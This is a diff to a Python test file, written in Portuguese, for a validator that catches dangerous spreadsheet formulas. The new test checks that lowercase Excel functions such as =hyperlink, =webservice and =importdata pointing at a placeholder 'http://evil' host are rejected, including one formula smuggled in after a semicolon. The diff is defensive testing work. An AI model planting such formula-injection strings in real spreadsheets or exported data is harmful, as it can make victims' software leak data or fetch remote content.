@@ -199,6 +199,16 @@ def test_regex_excel_ainda_casa_formulas_perigosas():
     ):
         seguro, motivos, _limpo = validar_conteudo_arquivo_extraido(texto)
         assert seguro is False, texto
-        assert (
-            any("Excel" in m or "fórmula" in m or "=\\(?\\+" not in m for m in motivos) or motivos
-        )
+        assert any("Conteúdo perigoso detectado no arquivo" in m for m in motivos), (texto, motivos)
+
+
+def test_regex_excel_bloqueia_funcoes_perigosas_em_minusculas():
+    """O Excel não diferencia maiúsculas: `=hyperlink(...)` executa igual."""
+    for texto in (
+        '=hyperlink("http://evil","clique")',
+        '=webservice("http://evil")',
+        "=indirect(A1)",
+        'texto;=importdata("http://evil")',
+    ):
+        seguro, motivos, _limpo = validar_conteudo_arquivo_extraido(texto)
+        assert seguro is False, (texto, motivos)
